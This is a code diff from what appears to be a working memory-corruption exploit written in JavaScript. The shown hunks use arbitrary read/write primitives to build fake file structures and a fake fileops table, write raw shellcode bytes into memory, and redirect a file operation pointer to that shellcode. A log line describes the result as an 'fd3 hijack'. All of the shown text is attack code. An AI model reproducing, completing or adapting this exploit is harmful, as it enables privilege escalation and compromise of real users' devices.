@@ -979,15 +979,17 @@ function run(){
                   plog("X1408S-PAYMAP","pay=0x"+PAY.toString(16));
                   // safe fileops table at 0x7000: every slot returns 0 (NOOP_UC)
                   var SAFE_OPS=0x7000n;
-                  var soArr=new Array(48).fill(0); for(var so6=0;so6<6;so6++) put64b(soArr,so6*8,NOOP_UC);
-                  for(var soAddr=SAFE_OPS; soAddr<SAFE_OPS+0x200n; soAddr+=0x30n) await wrChunk(soAddr,soArr);
+                  for(var soAddr=SAFE_OPS; soAddr<SAFE_OPS+0x200n; soAddr+=0x30n){
+                    for(var so6=0;so6<6;so6++) RW.write64(soAddr+BigInt(so6*8), NOOP_UC);
+                  }
                   // safe fake struct file on every idx*0x4000 page (idx 2..12)
                   for(var sfk=2; sfk<=64; sfk++){
                     var sfa=BigInt(sfk)*0x4000n;
-                    var sf=new Array(48).fill(0); put64b(sf,0x08,SAFE_OPS); put32b(sf,0x24,3); put32b(sf,0x28,1);
-                    await wrChunk(sfa,sf);
+                    RW.write64(sfa+0x08n, SAFE_OPS);
+                    RW.write32(sfa+0x24n, 3);
+                    RW.write32(sfa+0x28n, 1);
                   }
-                  var f0=new Array(48).fill(0); for(var ff0=0;ff0<6;ff0++) put64b(f0,ff0*8,NOOP_UC); await wrChunk(F,f0);
+                  for(var ff0=0;ff0<6;ff0++) RW.write64(F+BigInt(ff0*8), NOOP_UC);
                   for(var rb0=0; rb0<2040; rb0++) RW.write8(RBUF+BigInt(rb0),0);
                   RW.write8(RBUF+1n,254); RW.write8(RBUF+3n,127);
                   RW.write32(OLEN,2040);
@@ -1030,10 +1032,11 @@ function run(){
                     var hrv=RW.read64(rig2.F);
                     if(hrv!==ha){ highOk=false; highMap.push(mk+":BAD:0x"+hrv.toString(16)); }
                     else {
-                      var hb=new Array(48).fill(0); put64b(hb,0x08,SAFE_OPS); put32b(hb,0x24,3); put32b(hb,0x28,1);
-                      await wrChunk(ha,hb);
-                      var hv8=await rdLow(ha+8n,1), hv24=await rdLow(ha+0x24n,2);
-                      if(((hv8[0]>>>0)!==0x7000) || ((hv24[0]>>>0)!==3) || ((hv24[1]>>>0)!==1)){ highOk=false; highMap.push(mk+":VBAD:0x"+(hv8[0]>>>0).toString(16)+"/"+(hv24[0]>>>0).toString(16)+"/"+(hv24[1]>>>0).toString(16)); }
+                      RW.write64(ha+0x08n, SAFE_OPS);
+                      RW.write32(ha+0x24n, 3);
+                      RW.write32(ha+0x28n, 1);
+                      var hv8=RW.read64(ha+8n), hv24a=RW.read32(ha+0x24n)>>>0, hv24b=RW.read32(ha+0x28n)>>>0;
+                      if(hv8!==SAFE_OPS || hv24a!==3 || hv24b!==1){ highOk=false; highMap.push(mk+":VBAD:0x"+hv8.toString(16)+"/"+hv24a+"/"+hv24b); }
                       else highMap.push(mk+":OK");
                     }
                   }
@@ -1070,13 +1073,10 @@ function run(){
                     0x49,0xc7,0x43,0x20,0x37,0x13,0x00,0x00,
                     0x31,0xc0,
                     0xc3);
-                  for(var shOff=0; shOff<sh.length; shOff+=48){
-                    var shPart=sh.slice(shOff,shOff+48); while(shPart.length<48) shPart.push(0);
-                    await wrChunk(SHELL_UC+BigInt(shOff),shPart);
-                  }
-                  await wrChunk(NOOP_UC,[0x31,0xc0,0xc3]);
-                  await wr64only(P+8n,F);
-                  await wr64only(F+0x18n,SHELL_UC);
+                  RW.writeBytes(SHELL_UC, sh);
+                  RW.write8(NOOP_UC,0x31); RW.write8(NOOP_UC+1n,0xc0); RW.write8(NOOP_UC+2n,0xc3);
+                  RW.write64(P+8n,F);
+                  RW.write64(F+0x18n,SHELL_UC);
                   for(var mbz=0; mbz<0x30; mbz+=8) RW.write64(MB+BigInt(mbz),0n);
                   var SADDR=RBUF+0x7d0n, logFd=-1n;
                   // xiBryan fix: connect to a closed loopback port (127.0.0.1:1) so connect()
@@ -1091,11 +1091,11 @@ function run(){
                   plog("X1408S-LOGSOCK","fd=0x"+logFd.toString(16)+" rv=0x"+rawConn.toString(16));
                   
 ;
-                  await wr64only(P, P+0x800n);
-                  await wr64only(P+0x20n, 0x1357246800000002n);
-                  await wr64only(P+0x28n, 0x100000n);
-                  await wr64only(P+0x800n, 0x0000567800000000n);
-                  await wr64only(P+0x808n, 0n);
+                  RW.write64(P, P+0x800n);
+                  RW.write64(P+0x20n, 0x1357246800000002n);
+                  RW.write64(P+0x28n, 0x100000n);
+                  RW.write64(P+0x800n, 0x0000567800000000n);
+                  RW.write64(P+0x808n, 0n);
                   var SIGM=PAD+0xf80n, OLDM=PAD+0xf90n;
                   for(var siS=0; siS<16; siS++){ RW.write8(SIGM+BigInt(siS),0xff); RW.write8(OLDM+BigInt(siS),0); }
                   plog("X1408S-SETUP","fake-file/fake-socket P patched for fd3 hijack");
